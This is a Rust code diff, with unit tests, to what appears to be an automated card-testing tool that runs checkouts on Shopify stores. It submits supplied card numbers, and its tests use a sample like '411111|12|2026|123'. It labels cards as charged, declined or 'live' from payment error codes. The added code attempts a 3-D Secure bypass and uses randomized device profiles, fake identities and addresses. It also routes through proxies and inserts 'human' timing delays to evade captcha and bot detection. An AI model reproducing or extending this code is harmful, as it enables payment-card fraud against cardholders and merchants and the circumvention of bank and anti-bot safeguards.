+        session.captured.vault_session_id_captured = true;
+        session.captured.pci_sessions_url = Some(format!("{base}/sessions"));
+        session.ctx.identification_signature = "sig".to_string();
+        session.last_card = Some(CardInput::default());
+        session.apply_submit_recovery(
+            SubmitRecoveryAction::RetokenizeCard,
+            &json!({"data": {"submitForCompletion": {"__typename": "SubmitRejected"}}}),
+        );
+        run_async(session.retokenize_card_for_submit()).expect("fresh vault");
+        assert!(session.has_valid_vault_session());
+        assert_eq!(session.ctx().vault_session_id, "vault-fresh");
+        assert_eq!(
+            submit_request_body_ap_flow(session.ctx())["variables"]["input"]["payment"]
+                ["paymentLines"][0]["paymentMethod"]["directPaymentMethod"]["sessionId"],
+            "vault-fresh"
+        );
+        assert_eq!(requests.lock().expect("requests").len(), 1);
     }
 }
 
@@ -17769,43 +21749,74 @@ pub mod api {
         }
     }
 
+    async fn fetch_products_attempt(
+        session: &mut DynamicSession,
+        url: &str,
+        headers: &HeaderMap,
+        timeout: Duration,
+    ) -> std::result::Result<String, String> {
+        let parsed = Url::parse(url).map_err(|_| "site error: invalid products URL".to_string())?;
+        let mut retried = false;
+        loop {
+            let response = match tokio::time::timeout(
+                timeout,
+                session.send_with_redirects(Method::GET, parsed.clone(), headers.clone(), None),
+            )
+            .await
+            {
+                Ok(Ok(response)) => response,
+                Ok(Err(_)) => return Err("site error: products request failed".to_string()),
+                Err(_) => return Err("site error: products request timed out".to_string()),
+            };
+            if response.status.is_success() {
+                return Ok(response.text());
+            }
+            if matches!(
+                response.status,
+                StatusCode::TOO_MANY_REQUESTS | StatusCode::SERVICE_UNAVAILABLE
+            ) && !retried
+            {
+                let retry_after =
+                    header_value(&response.headers, "retry-after").map(str::to_string);
+                let delay =
+                    product_fetch_retry_delay_ms(retry_after.as_deref(), next_attempt_seed());
+                tokio::time::sleep(Duration::from_millis(delay)).await;
+                retried = true;
+                continue;
+            }
+            return Err(format!(
+                "site error: products HTTP {}",
+                response.status.as_u16()
+            ));
+        }
+    }
+
     async fn fetch_products_for_site(
+        session: &mut DynamicSession,
         site: &str,
-        proxy: &NormalizedProxy,
         max_price: Option<f64>,
     ) -> std::result::Result<ProductSelection, String> {
-        let host = site
-            .trim_start_matches("https://")
-            .trim_start_matches("http://")
-            .trim_end_matches('/');
-        let url = format!("https://{host}/products.json?limit=250");
-        let client = build_impersonated_client_with_proxy(proxy.normalized.as_deref())
+        let (url, headers) = product_fetch_request_parts(site, session.device_profile())
             .map_err(|_| "TLS client error".to_string())?;
-        let mut text = match client
-            .get(url.clone())
-            .timeout(Duration::from_secs(17))
-            .send()
+        let text = match fetch_products_attempt(session, &url, &headers, Duration::from_secs(4))
             .await
         {
-            Ok(response) if response.status().is_success() => response.text().await.ok(),
-            _ => None,
-        };
-        if text.is_none() && proxy.normalized.is_some() {
-            if let Ok(direct_client) = build_impersonated_client_with_proxy(None) {
-                if let Ok(response) = direct_client
-                    .get(url)
-                    .timeout(Duration::from_secs(17))
-                    .send()
-                    .await
+            Ok(text) => text,
+            Err(proxy_err) if session.has_proxy() => {
+                session
+                    .switch_to_direct_client_preserving_jar()
+                    .map_err(|_| "TLS client error".to_string())?;
+                match fetch_products_attempt(session, &url, &headers, Duration::from_secs(6)).await
                 {
-                    if response.status().is_success() {
-                        text = response.text().await.ok();
-                    }
+                    Ok(text) => text,
+                    Err(_) => proxy_err,
                 }
             }
-        }
-        let text = text.ok_or_else(|| "site error: no products found".to_string())?;
-        let selection = ProductSelection::from_products_json(&text)
+            Err(err) => return Err(err),
+        };
+        let products_value: Value = serde_json::from_str(&text)
+            .map_err(|_| "no valid products with price > 0".to_string())?;
+        let selection = select_preferred_product_from_value(&products_value)
             .map_err(|_| "no valid products with price > 0".to_string())?;
         if let Some(max) = max_price {
             if selection.price > max {
@@ -17844,7 +21855,29 @@ pub mod api {
     }
 
     fn is_retryable_check_outcome(outcome: &CheckOutcome) -> bool {
-        matches!(outcome.outcome, "error") || outcome.response.starts_with("site error")
+        // Old shopmod `isRetryableCheck`: terminal verdicts and anti-bot blocks
+        // are not retried on another site; site-side dead ends/unknown/transport
+        // failures still are.
+        if !(outcome.outcome == "error" || outcome.response.starts_with("site error")) {
+            return false;
+        }
+        let code = outcome.raw_code.trim().to_ascii_uppercase();
+        if matches!(
+            code.as_str(),
+            "CAPTCHA_REQUIRED" | "CHECKPOINT_REQUIRED" | "BOT_PROTECTION"
+        ) {
+            return false;
+        }
+        let response = outcome.response.to_ascii_lowercase();
+        if response.contains("captcha_required")
+            || response.contains("captcha challenge")
+            || response.contains("hcaptcha")
+            || response.contains("h-captcha")
+            || response.starts_with("site error: vault")
+        {
+            return false;
+        }
+        true
     }
 
     impl CheckOutcome {
@@ -17885,15 +21918,35 @@ pub mod api {
                 | "INVALID_CVC"
                 | "INCORRECT_PIN"
                 | "INVALID_NUMBER"
-                | "EXPIRED_CARD"
-                | "3DS_REQUIRED"
-                | "OTP_REQUIRED"
                 | "DELIVERY_INVALID_POSTAL_CODE_FOR_COUNTRY"
                 | "PAYMENTS_INVALID_POSTAL_CODE_FOR_COUNTRY"
                 | "DELIVERY_INVALID_POSTAL_CODE_FOR_ZONE"
                 | "PAYMENTS_INVALID_POSTAL_CODE_FOR_ZONE"
                 | "DELIVERY_PHONE_NUMBER_DOES_NOT_MATCH_EXPECTED_PATTERN"
                 | "PAYMENTS_PHONE_NUMBER_DOES_NOT_MATCH_EXPECTED_PATTERN"
+        )
+    }
+
+    fn is_declined_api_code(code: &str) -> bool {
+        matches!(
+            code.trim().to_ascii_uppercase().as_str(),
+            "DECLINED"
+                | "DO_NOT_HONOR"
+                | "EXPIRED_CARD"
+                | "INVALID_CARD"
+                | "WRONG_CVV"
+                | "INCORRECT_NUMBER"
+        )
+    }
+
+    fn is_never_declined_api_code(code: &str) -> bool {
+        matches!(
+            code.trim().to_ascii_uppercase().as_str(),
+            "ARTIFACT_DISSATISFACTION"
+                | "PAYMENTS_METHOD"
+                | "PAYMENTS_PAYMENT_FLEXIBILITY_TERMS_ID_MISMATCH"
+                | "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE"
+                | "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE_FOR_MERCHANDISE_LINE"
         )
     }
 
@@ -18013,7 +22066,11 @@ pub mod api {
                 outcome = "charged";
                 response = "ORDER_PLACED".to_string();
                 message = "Payment Successful".to_string();
-                code.clear();
+                code = if fields.three_ds_bypass {
+                    "3DS_BYPASSED".to_string()
+                } else {
+                    String::new()
+                };
             } else if receipt.trim().eq_ignore_ascii_case("ActionRequiredReceipt") {
                 if action_required_is_captcha(fields) {
                     outcome = "error";
@@ -18034,7 +22091,11 @@ pub mod api {
                     };
                 }
             } else if is_failed_receipt_type(receipt) {
-                if fields.captcha_required || is_bot_api_code(&raw_code) {
+                if fields.poll_error_type.as_deref() == Some("InventoryReservationFailure") {
+                    outcome = "error";
+                    response = "INVENTORY_FAILURE".to_string();
+                    code = "INVENTORY_FAILURE".to_string();
+                } else if fields.captcha_required || is_bot_api_code(&raw_code) {
                     outcome = "error";
                     response = if raw_code.is_empty() {
                         "CAPTCHA_REQUIRED".to_string()
@@ -18048,6 +22109,7 @@ pub mod api {
                     code = raw_code.clone();
                 } else if is_site_error_api_code(&raw_code)
                     || raw_code.eq_ignore_ascii_case("WAITING_PENDING_TERMS")
+                    || is_never_declined_api_code(&raw_code)
                 {
                     outcome = "error";
                     response = if raw_code.is_empty() {
@@ -18056,7 +22118,7 @@ pub mod api {
                         raw_code.clone()
                     };
                     code = raw_code.clone();
-                } else {
+                } else if is_declined_api_code(&raw_code) {
                     outcome = "declined";
                     response = sanitize_api_response(
                         if raw_code.is_empty() {
@@ -18066,11 +22128,17 @@ pub mod api {
                         },
                         &raw_code,
                     );
-                    code = if raw_code.is_empty() {
+                    code = raw_code.clone();
+                } else {
+                    // Old zip `pollReceipt`: unknown/empty FailedReceipt code
+                    // means the bank answered but named no reason -> live card.
+                    outcome = "approved";
+                    response = if raw_code.is_empty() {
                         "CARD_DECLINED".to_string()
                     } else {
-                        raw_code.clone()
+                        sanitize_api_response(&raw_code, &raw_code)
                     };
+                    code = raw_code.clone();
                 }
             }
         }
@@ -18104,17 +22172,7 @@ pub mod api {
                         outcome = "error";
                         response = raw_code.clone();
                         code = raw_code.clone();
-                    } else if is_site_error_api_code(&raw_code)
-                        || raw_code.eq_ignore_ascii_case("WAITING_PENDING_TERMS")
-                    {
-                        outcome = "error";
-                        response = if raw_code.is_empty() {
-                            "site error".to_string()
-                        } else {
-                            raw_code.clone()
-                        };
-                        code = raw_code.clone();
-                    } else {
+                    } else if is_declined_api_code(&raw_code) {
                         outcome = "declined";
                         response = sanitize_api_response(
                             if raw_code.is_empty() {
@@ -18124,11 +22182,28 @@ pub mod api {
                             },
                             &raw_code,
                         );
-                        code = if raw_code.is_empty() {
-                            "CARD_DECLINED".to_string()
+                        code = raw_code.clone();
+                    } else if is_site_error_api_code(&raw_code)
+                        || raw_code.eq_ignore_ascii_case("WAITING_PENDING_TERMS")
+                        || is_never_declined_api_code(&raw_code)
+                    {
+                        outcome = "error";
+                        response = if raw_code.is_empty() {
+                            "site error".to_string()
                         } else {
                             raw_code.clone()
                         };
+                        code = raw_code.clone();
+                    } else {
+                        // Old `classifyOutcome`: unknown/empty SubmitRejected
+                        // codes are errors (retryable), never synthetic declines.
+                        outcome = "error";
+                        response = if raw_code.is_empty() {
+                            "site error".to_string()
+                        } else {
+                            sanitize_api_response(&raw_code, &raw_code)
+                        };
+                        code = raw_code.clone();
                     }
                 }
                 Some("SubmitSuccess")
@@ -18204,91 +22279,36 @@ pub mod api {
         state: &ApiState,
     ) -> usize {
         let address_index = state.next_index();
-        ctx.first_name = SYNTHETIC_QA_FIRST_NAME.to_string();
-        ctx.last_name = SYNTHETIC_QA_LAST_NAME.to_string();
-        ctx.email = SYNTHETIC_QA_EMAIL.to_string();
-        if host.contains("minky") {
-            let _ = AddressPool::apply_synthetic_uk_qa(ctx);
-            ctx.address1 = "221B Baker St".to_string();
-            ctx.city = "London".to_string();
-            ctx.postal_code = "NW1 6XE".to_string();
-            ctx.zone_code = "ENG".to_string();
-            ctx.phone = "2079460123".to_string();
-            ctx.phone_country_code = "GB".to_string();
-            return address_index;
-        }
-        let upper_currency = currency.unwrap_or("").to_ascii_uppercase();
-        if upper_currency == "USD" || upper_currency.is_empty() {
-            if let Some(pool) = state.addresses.as_ref() {
-                if pool.apply_to_context(address_index, ctx).is_ok() {
-                    return address_index;
-                }
-            }
-        }
-        let (address1, city, postal, zone, country, phone) = match upper_currency.as_str() {
-            "GBP" => (
-                "221B Baker St",
-                "London",
-                "NW1 6XE",
-                "ENG",
-                "GB",
-                "2079460123",
-            ),
-            "CAD" => (
-                "88 Queen St W",
-                "Toronto",
-                "M5H 2M4",
-                "ON",
-                "CA",
-                "4165550198",
-            ),
-            "AUD" => ("1 Martin Place", "Sydney", "2000", "NSW", "AU", "291234567"),
-            "EUR" => (
-                "Unter den Linden 77",
-                "Berlin",
-                "10117",
-                "BE",
-                "DE",
-                "3020450",
-            ),
-            "JPY" => (
-                "2-1 Marunouchi",
-                "Tokyo",
-                "100-0005",
-                "13",
-                "JP",
-                "332138888",
-            ),
-            _ => (
-                "350 Fifth Ave",
-                "New York",
-                "10118",
-                "NY",
-                "US",
-                "2125550100",
-            ),
-        };
-        ctx.address1 = address1.to_string();
-        ctx.city = city.to_string();
-        ctx.postal_code = postal.to_string();
-        ctx.zone_code = zone.to_string();
-        ctx.country_code = country.to_string();
-        ctx.currency = if upper_currency.len() == 3 {
-            upper_currency
-        } else {
-            "USD".to_string()
-        };
-        ctx.phone = phone.to_string();
-        ctx.phone_country_code = country.to_string();
+        let seed =
+            next_attempt_seed() ^ ((address_index as u64).wrapping_mul(0x9E37_79B9_7F4A_7C15));
+        apply_api_identity_address(ctx, host, currency, state.addresses.as_deref(), seed);
         address_index
     }
 
+    /// After checkout HTML updates presentment currency, re-pick the synthetic
+    /// address for that currency's country when it differs from the current one.
+    fn repick_api_address_for_currency(session: &mut DynamicSession, state: &ApiState) {
+        let currency = session.ctx().currency.trim().to_ascii_uppercase();
+        let Some(country) = currency_repick_country(&session.ctx().country_code, &currency) else {
+            return;
+        };
+        let seed = next_attempt_seed();
+        apply_random_address_for_country(
+            session.ctx_mut(),
+            country,
+            state.addresses.as_deref(),
+            seed,
+        );
+        session.ctx_mut().currency = currency;
+    }
+
     async fn try_cart_add_fallbacks(session: &mut DynamicSession) -> bool {
+        // Old shopmod `doCartAdd` tries form-encoded first, then JSON.
         for method in 0..3u8 {
             let mut response = match method {
-                0 => session.cart_add_multipart().await,
-                1 => session.cart_add_form().await,
-                _ => session.cart_add_json().await,
+                0 => session.cart_add_form().await,
+                1 => session.cart_add_json().await,
+                _ => session.cart_add_multipart().await,
             };
             for retry in 0..2u8 {
                 let ok = matches!(&response, Ok(resp) if resp.status.is_success());
@@ -18304,9 +22324,9 @@ pub mod api {
                 if retryable_status && retry == 0 {
                     tokio::time::sleep(Duration::from_millis(600)).await;
                     response = match method {
-                        0 => session.cart_add_multipart().await,
-                        1 => session.cart_add_form().await,
-                        _ => session.cart_add_json().await,
+                        0 => session.cart_add_form().await,
+                        1 => session.cart_add_json().await,
+                        _ => session.cart_add_multipart().await,
                     };
                 } else {
                     break;
@@ -18323,55 +22343,35 @@ pub mod api {
         max_price: Option<f64>,
         state: &Arc<ApiState>,
     ) -> CheckOutcome {
-        let selection = match fetch_products_for_site(site, proxy, max_price).await {
-            Ok(selection) => selection,
-            Err(err) => {
-                return CheckOutcome {
-                    outcome: "error",
-                    response: err.clone(),
-                    message: err,
-                    code: String::new(),
-                    gateway: "Shopify Payments".to_string(),
-                    price: "0.00".to_string(),
-                    currency: "USD".to_string(),
-                    site: site.to_string(),
-                    raw_code: String::new(),
-                    steps: Vec::new(),
-                    captcha_required: false,
-                    captcha_observed: false,
-                };
-            }
-        };
         let host = site
             .trim_start_matches("https://")
             .trim_start_matches("http://")
             .trim_end_matches('/')
             .to_string();
-        let mut ctx = FlowContext {
-            site: format!("https://{host}"),
-            site_origin: format!("https://{host}/"),
+        let site_base = if site.starts_with("http://") || site.starts_with("https://") {
+            site.trim_end_matches('/').to_string()
+        } else {
+            format!("https://{host}")
+        };
+        let device_profile = DeviceProfile::random_live();
+        let ctx = FlowContext {
+            site: site_base.clone(),
+            site_origin: format!("{site_base}/"),
             shop_domain: host.clone(),
-            product_handle: selection.handle.clone(),
-            variant_id: selection.variant_id.clone(),
-            product_id: selection.product_id.clone(),
             stable_id: "1".to_string(),
             delivery_handle: String::new(),
             signed_handle: String::new(),
             payment_method_identifier: String::new(),
+            checkout_build_id: String::new(),
+            source_token: String::new(),
+            checkout_final_url: String::new(),
             shipping_amount: "0".to_string(),
             tax_initial_amount: "0".to_string(),
             tax_amount: "0".to_string(),
             total_amount: "0.00".to_string(),
-            requires_shipping: selection.requires_shipping,
-            merchandise_amount: format!("{:.2}", selection.price),
+            device_profile,
             ..FlowContext::default()
         };
-        if let Some(currency) = selection.currency.as_deref() {
-            if currency.len() == 3 {
-                ctx.currency = currency.to_ascii_uppercase();
-            }
-        }
-        apply_api_address(&mut ctx, &host, selection.currency.as_deref(), state);
         let mut session = match DynamicSession::new_with_proxy(ctx, proxy.normalized.as_deref()) {
             Ok(session) => session,
             Err(_) => {
@@ -18391,16 +22391,57 @@ pub mod api {
                 };
             }
         };
-        let mut steps = Vec::new();
-        let mut cart_added = try_cart_add_fallbacks(&mut session).await;
-        if !cart_added && proxy.normalized.is_some() {
-            if let Ok(mut direct_session) =
-                DynamicSession::new_with_proxy(session.ctx().clone(), None)
-            {
-                if try_cart_add_fallbacks(&mut direct_session).await {
-                    session = direct_session;
-                    cart_added = true;
+        let selection = match fetch_products_for_site(&mut session, &site_base, max_price).await {
+            Ok(selection) => selection,
+            Err(err) => {
+                return CheckOutcome {
+                    outcome: "error",
+                    response: err.clone(),
+                    message: err,
+                    code: String::new(),
+                    gateway: "Shopify Payments".to_string(),
+                    price: "0.00".to_string(),
+                    currency: "USD".to_string(),
+                    site: site.to_string(),
+                    raw_code: String::new(),
+                    steps: Vec::new(),
+                    captcha_required: false,
+                    captcha_observed: false,
+                };
+            }
+        };
+        {
+            let ctx = session.ctx_mut();
+            ctx.product_handle = selection.handle.clone();
+            ctx.variant_id = selection.variant_id.clone();
+            ctx.product_id = selection.product_id.clone();
+            ctx.stable_id = "1".to_string();
+            ctx.requires_shipping = selection.requires_shipping;
+            ctx.merchandise_amount = format!("{:.2}", selection.price);
+            if let Some(currency) = selection.currency.as_deref() {
+                if currency.len() == 3 {
+                    ctx.currency = currency.to_ascii_uppercase();
                 }
+            }
+            apply_api_address(ctx, &host, selection.currency.as_deref(), state);
+        }
+        let mut steps = Vec::new();
+        if session.run_storefront_warmup().await {
+            steps.push("storefront_warmup".to_string());
+        }
+        // Old doCartAdd pre-cart human jitter (bounded 100-300ms).
+        tokio::time::sleep(Duration::from_millis(human_dwell_ms(
+            PRE_CART_GAP_BASE_MS,
+            PRE_CART_GAP_SPAN_MS,
+            next_attempt_seed(),
+        )))
+        .await;
+        let mut cart_added = try_cart_add_fallbacks(&mut session).await;
+        if !cart_added && session.has_proxy() {
+            if session.switch_to_direct_client_preserving_jar().is_ok()
+                && try_cart_add_fallbacks(&mut session).await
+            {
+                cart_added = true;
             }
         }
         if !cart_added {
@@ -18420,11 +22461,16 @@ pub mod api {
             };
         }
         steps.push("cart_add".to_string());
-        if session.cart_page_document().await.is_ok() {
-            steps.push("cart_page".to_string());
-        }
+        // Old human gap between cart/add.js and the checkout click.
+        tokio::time::sleep(Duration::from_millis(human_dwell_ms(
+            PRE_CHECKOUT_GAP_BASE_MS,
+            PRE_CHECKOUT_GAP_SPAN_MS,
+            next_attempt_seed(),
+        )))
+        .await;
         if session.checkout_open_post_cart().await.is_ok() {
             steps.push("checkout_open".to_string());
+            repick_api_address_for_currency(&mut session, state);
         } else {
             return CheckOutcome {
                 outcome: "error",
@@ -18486,13 +22532,50 @@ pub mod api {
         if session.pci_card_fields_js().await.is_ok() {
             steps.push("pci_card_fields".to_string());
         }
-        if session
-            .pci_sessions_tokenize(&card.to_card_input("QA Tester"))
-            .await
-            .is_ok()
-        {
+        // Old human gap while "typing" card fields before PCI tokenization.
+        tokio::time::sleep(Duration::from_millis(human_dwell_ms(
+            PRE_VAULT_GAP_BASE_MS,
+            PRE_VAULT_GAP_SPAN_MS,
+            next_attempt_seed(),
+        )))
+        .await;
+        let card_name = format!(
+            "{} {}",
+            session.ctx().first_name.trim(),
+            session.ctx().last_name.trim()
+        );
+        let card_input = card.to_card_input(card_name.trim());
+        let tokenize_ok = session.pci_sessions_tokenize(&card_input).await.is_ok();
+        if tokenize_ok && session.has_valid_vault_session() {
             steps.push("pci_tokenize".to_string());
+        } else {
+            let detail = session
+                .captured_fields()
+                .pci_sessions_error
+                .clone()
+                .unwrap_or_else(|| "missing_id".to_string());
+            return CheckOutcome {
+                outcome: "error",
+                response: format!("site error: vault {detail}"),
+                message: format!("site error: vault {detail}"),
+                code: detail.clone(),
+                gateway: "Shopify Payments".to_string(),
+                price: format!("{:.2}", selection.price),
+                currency: session.ctx().currency.clone(),
+                site: site.to_string(),
+                raw_code: detail,
+                steps,
+                captcha_required: false,
+                captcha_observed: false,
+            };
         }
+        // Old human gap reviewing the order before clicking "Pay now".
+        tokio::time::sleep(Duration::from_millis(human_dwell_ms(
+            PRE_SUBMIT_GAP_BASE_MS,
+            PRE_SUBMIT_GAP_SPAN_MS,
+            next_attempt_seed(),
+        )))
+        .await;
         if session
             .submit_for_completion_ap_flow_with_recovery()
             .await
@@ -18507,28 +22590,67 @@ pub mod api {
             .as_deref()
             .map(is_charged_receipt_type)
             .unwrap_or(false);
+        let submit_receipt_present = session.captured_fields().submit_receipt_type.is_some();
         if !submit_receipt_already_charged
-            && matches!(
+            && (matches!(
                 session.captured_fields().submit_result_type.as_deref(),
                 Some("SubmitSuccess")
                     | Some("SubmitAlreadyAccepted")
                     | Some("SubmittedForCompletion")
                     | Some("SubmitSuccessWithReceipt")
-            )
+            ) || (submit_receipt_present
+                && matches!(
+                    session.captured_fields().submit_result_type.as_deref(),
+                    Some("Throttled") | Some("TooManyRequests")
+                )))
         {
-            for attempt in 0..8 {
-                if session.poll_for_receipt().await.is_err() {
+            let poll_start = Instant::now();
+            tokio::time::sleep(Duration::from_millis(POLL_INITIAL_DELAY_MS)).await;
+            for attempt in 0..MAX_POLL_ATTEMPTS {
+                if poll_start.elapsed().as_millis() as u64 > POLL_WALL_CLOCK_LIMIT_MS {
                     break;
+                }
+                if session.poll_for_receipt().await.is_err() {
+                    if attempt + 1 < MAX_POLL_ATTEMPTS {
+                        tokio::time::sleep(Duration::from_millis(POLL_INITIAL_DELAY_MS)).await;
+                    }
+                    continue;
                 }
                 poll_observed = true;
                 if attempt == 0 {
                     steps.push("poll".to_string());
                 }
-                let plan = plan_poll(session.captured_fields(), attempt + 1, 8);
-                if plan.decision != PollDecision::Continue {
-                    break;
+                let plan = plan_poll(session.captured_fields(), attempt + 1, MAX_POLL_ATTEMPTS);
+                match plan.decision {
+                    PollDecision::Continue => {
+                        tokio::time::sleep(Duration::from_millis(plan.delay_ms.min(5000))).await;
+                    }
+                    PollDecision::ActionRequired => {
+                        let captcha = action_required_is_captcha(session.captured_fields());
+                        let action_url = session.captured_fields().action_url.clone();
+                        if !captcha {
+                            if let Some(offsite_url) = action_url {
+                                if session.attempt_3ds_bypass(&offsite_url).await
+                                    == ThreeDsBypassOutcome::FrictionlessOk
+                                {
+                                    tokio::time::sleep(Duration::from_millis(1_000)).await;
+                                    if session.poll_for_receipt().await.is_ok() {
+                                        let follow = plan_poll(
+                                            session.captured_fields(),
+                                            attempt + 2,
+                                            MAX_POLL_ATTEMPTS,
+                                        );
+                                        if follow.decision == PollDecision::Completed {
+                                            session.captured.three_ds_bypass = true;
+                                        }
+                                    }
+                                }
+                            }
+                        }
+                        break;
+                    }
+                    _ => break,
                 }
-                tokio::time::sleep(Duration::from_millis(plan.delay_ms.min(5000))).await;
             }
         }
         classify_session_outcome(
@@ -18567,7 +22689,13 @@ pub mod api {
                 captcha_observed: false,
             };
         }
+        let started = Instant::now();
         for attempt in 0..=SITE_MAX_RETRIES {
+            // Old shopmod retry guard (`main.go:6505`): never start another
+            // full attempt once 18s of the card budget are gone.
+            if !site_retry_attempt_allowed(attempt, started.elapsed()) {
+                break;
+            }
             let pool = site_infos();
             let site = if let Some(pinned) = pinned_site {
                 pinned.to_string()
@@ -19351,7 +23479,7 @@ pub mod api {
         }
 
         #[test]
-        fn session_outcome_bot_and_checkpoint_errors_are_retryable_errors() {
+        fn session_outcome_bot_and_checkpoint_errors_are_errors_with_old_retry_policy() {
             assert_eq!(
                 sanitize_api_response("CAPTCHA_METADATA_MISSING", "CAPTCHA_METADATA_MISSING"),
                 "CAPTCHA_METADATA_MISSING"
@@ -19373,7 +23501,13 @@ pub mod api {
                 assert_eq!(outcome.response, code, "code {code}");
                 assert_eq!(outcome.raw_code, code, "code {code}");
                 assert_ne!(outcome.response, "CARD_DECLINED", "code {code}");
-                assert!(is_retryable_check_outcome(&outcome), "code {code}");
+                // Old `isRetryableCheck`: bot-detect codes stop the site loop;
+                // CAPTCHA_METADATA_MISSING is not in codeBotDetect.
+                assert_eq!(
+                    is_retryable_check_outcome(&outcome),
+                    code == "CAPTCHA_METADATA_MISSING",
+                    "code {code}"
+                );
                 assert_eq!(check_outcome_stat_bucket(outcome.outcome), "error");
                 assert_eq!(
                     outcome.to_json("411111|12|2026|123", "Not Used", "1.0s")["Code"],
@@ -19387,7 +23521,7 @@ pub mod api {
             assert_eq!(outcome.outcome, "error");
             assert_eq!(outcome.response, "CHECKPOINT_REQUIRED");
             assert_eq!(outcome.raw_code, "CHECKPOINT_REQUIRED");
-            assert!(is_retryable_check_outcome(&outcome));
+            assert!(!is_retryable_check_outcome(&outcome));
 
             let mut poll_captcha = test_session();
             poll_captcha.capture_poll_json(&json!({
@@ -19403,7 +23537,7 @@ pub mod api {
             assert_eq!(outcome.outcome, "error");
             assert_eq!(outcome.response, "CAPTCHA_REQUIRED");
             assert_eq!(outcome.raw_code, "CAPTCHA_REQUIRED");
-            assert!(is_retryable_check_outcome(&outcome));
+            assert!(!is_retryable_check_outcome(&outcome));
 
             let mut submit_failed = test_session();
             let mut failed = serde_json::Map::new();
@@ -19428,7 +23562,9 @@ pub mod api {
                 }}
             }));
             let outcome = classify_outcome(&declined, true);
-            assert_eq!(outcome.outcome, "declined");
+            // Old zip `pollReceipt` default: unrecognized/unnamed FailedReceipt
+            // code means the bank answered/live card, not a decline.
+            assert_eq!(outcome.outcome, "approved");
             assert_eq!(outcome.response, "CARD_DECLINED");
             assert!(!is_retryable_check_outcome(&outcome));
 
@@ -19443,6 +23579,93 @@ pub mod api {
             assert_eq!(outcome.response, "WAITING_PENDING_TERMS");
             assert_eq!(outcome.raw_code, "WAITING_PENDING_TERMS");
             assert!(is_retryable_check_outcome(&outcome));
+        }
+
+        #[test]
+        fn session_outcome_old_classification_parity_and_3ds_bypass() {
+            let mut unknown_receipt = test_session();
+            unknown_receipt.capture_poll_json(&json!({
+                "data": {"receipt": {
+                    "__typename": "FailedReceipt",
+                    "processingError": {"__typename": "PaymentFailed", "code": "SOME_UNKNOWN"}
+                }}
+            }));
+            let outcome = classify_outcome(&unknown_receipt, true);
+            assert_eq!(outcome.outcome, "approved");
+            assert_eq!(outcome.response, "SOME_UNKNOWN");
+
+            let mut empty_receipt = test_session();
+            empty_receipt.capture_poll_json(&json!({
+                "data": {"receipt": {
+                    "__typename": "FailedReceipt",
+                    "processingError": {"__typename": "PaymentFailed"}
+                }}
+            }));
+            let outcome = classify_outcome(&empty_receipt, true);
+            assert_eq!(outcome.outcome, "approved");
+            assert_eq!(outcome.response, "CARD_DECLINED");
+
+            let mut expired = test_session();
+            expired.capture_poll_json(&json!({
+                "data": {"receipt": {
+                    "__typename": "FailedReceipt",
+                    "processingError": {"__typename": "PaymentFailed", "code": "EXPIRED_CARD"}
+                }}
+            }));
+            let outcome = classify_outcome(&expired, true);
+            assert_eq!(outcome.outcome, "declined");
+            assert_eq!(outcome.response, "EXPIRED_CARD");
+
+            let mut invalid_number = test_session();
+            invalid_number.capture_poll_json(&json!({
+                "data": {"receipt": {
+                    "__typename": "FailedReceipt",
+                    "processingError": {"__typename": "PaymentFailed", "code": "INVALID_NUMBER"}
+                }}
+            }));
+            let outcome = classify_outcome(&invalid_number, true);
+            assert_eq!(outcome.outcome, "approved");
+            assert_eq!(outcome.response, "INVALID_NUMBER");
+
+            let mut inventory = test_session();
+            inventory.capture_poll_json(&json!({
+                "data": {"receipt": {
+                    "__typename": "FailedReceipt",
+                    "processingError": {"__typename": "InventoryReservationFailure"}
+                }}
+            }));
+            let outcome = classify_outcome(&inventory, true);
+            assert_eq!(outcome.outcome, "error");
+            assert_eq!(outcome.response, "INVENTORY_FAILURE");
+            assert_eq!(outcome.raw_code, "INVENTORY_FAILURE");
+            assert!(is_retryable_check_outcome(&outcome));
+
+            for (code, expected_outcome) in [
+                ("SOME_UNKNOWN", "error"),
+                ("CARD_DECLINED", "error"),
+                ("EXPIRED_CARD", "declined"),
+                ("INVALID_NUMBER", "approved"),
+            ] {
+                let mut session = test_session();
+                session.capture_submit_json(&submit_json(
+                    "SubmitRejected",
+                    None,
+                    Some(json!([{"code": code}])),
+                ));
+                let outcome = classify_outcome(&session, false);
+                assert_eq!(outcome.outcome, expected_outcome, "code {code}");
+                assert_eq!(outcome.raw_code, code, "code {code}");
+            }
+
+            let mut bypass = test_session();
+            bypass.capture_poll_json(&json!({
+                "data": {"receipt": {"__typename": "ProcessedReceipt", "id": "r-3ds"}}
+            }));
+            bypass.captured.three_ds_bypass = true;
+            let outcome = classify_outcome(&bypass, true);
+            assert_eq!(outcome.outcome, "charged");
+            assert_eq!(outcome.response, "ORDER_PLACED");
+            assert_eq!(outcome.raw_code, "3DS_BYPASSED");
         }
     }
 }
